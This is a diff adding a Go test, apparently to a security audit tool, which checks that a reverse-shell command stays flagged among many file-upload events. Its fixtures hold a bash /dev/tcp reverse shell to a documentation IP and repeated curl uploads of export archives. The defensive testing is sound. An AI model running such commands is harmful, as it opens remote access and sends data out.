@@ -18,6 +18,22 @@ import (
 	"guardian/model"
 )
 
+func TestAuditTrafficQuotaPreservesSuspiciousCommands(t *testing.T) {
+	var events []*auditEvent
+	for i := range 85 {
+		events = append(events, &auditEvent{userType: "USER_CMD", user: map[string]string{
+			"cmd": fmt.Sprintf("curl -T /tmp/export-%d.zip https://backup.example.com/", i),
+		}})
+	}
+	events = append(events, &auditEvent{userType: "USER_CMD", user: map[string]string{
+		"cmd": "bash -i >& /dev/tcp/192.0.2.1/1234 0>&1",
+	}})
+	got := AuditLogFindings(events, model.SourceScope{})
+	if len(got) != 21 || got[0].Category != "可疑 execve" {
+		t.Fatalf("got %d items; missing suspicious command or incorrect traffic cap", len(got))
+	}
+}
+
 func TestAuditRotationMergeAndCutoff(t *testing.T) {
 	dir := t.TempDir()
 	current := "type=EXECVE msg=audit(1700000000.125:44): argc=3 a0=\"sh\" a1=\"-c\" a2=6563686f206f6b\n" +
